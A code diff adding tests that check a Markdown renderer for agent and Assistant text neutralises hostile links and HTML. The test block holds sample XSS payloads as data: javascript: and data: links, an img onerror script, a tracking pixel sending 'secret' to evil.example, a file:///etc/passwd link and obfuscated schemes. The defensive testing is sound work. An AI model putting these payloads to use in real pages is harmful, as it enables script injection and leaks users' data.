@@ -1,7 +1,7 @@
 import { createElement, type ReactNode } from "react";
 import { renderToStaticMarkup } from "react-dom/server";
 import { describe, expect, it } from "vitest";
-import { Markdown, type LinkRenderer } from "./markdown";
+import { Markdown, webLink, type LinkRenderer } from "./markdown";
 
 const noLinks: LinkRenderer = () => undefined;
 const render = (source: string, renderLink: LinkRenderer = noLinks) => renderToStaticMarkup(createElement(Markdown, { source, renderLink }));
@@ -53,5 +53,55 @@ describe("rendering a Brain page's Markdown", () => {
     const html = render("![a chart](https://example.com/x.png)");
     expect(html).toContain("a chart");
     expect(html).not.toContain("<img");
+  });
+});
+
+describe("rendering agent and Assistant text, which may carry what it read in mail and web pages", () => {
+  const hostile = [
+    "Here is **what I found**:",
+    "",
+    "- [the docs](https://example.com/docs)",
+    "- [write to Dana](mailto:dana@example.com)",
+    "- [run me](javascript:alert(1)) and [a data link](data:text/html,<script>alert(1)</script>) and [a page here](/settings)",
+    "",
+    "![tracking pixel](https://evil.example/pixel.png?q=secret)",
+    '<img src="https://evil.example/x.png" onerror="alert(1)"> <a href="https://evil.example">raw</a>',
+  ].join("\n");
+  const html = render(hostile, webLink);
+
+  it("links only http, https and mailto addresses, each in a new tab without telling the page who opened it", () => {
+    expect(html).toContain('<a href="https://example.com/docs" target="_blank" rel="noopener noreferrer"');
+    expect(html).toContain('<a href="mailto:dana@example.com" target="_blank" rel="noopener noreferrer"');
+    expect(html.match(/<a /g)).toHaveLength(2);
+  });
+
+  it("shows a javascript:, data: or relative link as its words alone", () => {
+    expect(html).toContain("run me");
+    expect(html).toContain("a data link");
+    expect(html).toContain("a page here");
+    expect(html).not.toContain("javascript:");
+    expect(html).not.toContain('href="data:');
+    expect(html).not.toContain('href="/settings"');
+  });
+
+  it("loads no image, showing a Markdown image as its alt text, and keeps raw HTML as text", () => {
+    expect(html).not.toContain("<img");
+    expect(html).not.toContain("evil.example/pixel.png");
+    expect(html).toContain("tracking pixel");
+    expect(html).toContain("&lt;img src=");
+    expect(html).toContain("&lt;a href=");
+    expect(html).toMatch(/<strong[^>]*>what I found<\/strong>/);
+  });
+
+  it("refuses links whose scheme hides behind case or spaces", () => {
+    for (const href of ["JavaScript:alert(1)", " javascript:alert(1)", "java\tscript:alert(1)", "vbscript:x", "file:///etc/passwd", "//evil.example/x"]) {
+      expect(webLink(href, "x"), href).toBeUndefined();
+    }
+  });
+
+  it("has a compact variant for chat bubbles, log lines and Inbox rows: headings no bigger than the text, and tight spacing", () => {
+    const compact = renderToStaticMarkup(createElement(Markdown, { source: "# Answer\n\nOne line.", renderLink: webLink, compact: true }));
+    expect(compact).toMatch(/<h1[^>]*>Answer<\/h1>/);
+    expect(compact).not.toMatch(/\btext-(base|lg|xl)\b|\bmt-[45]\b|\bgap-3\b/);
   });
 });
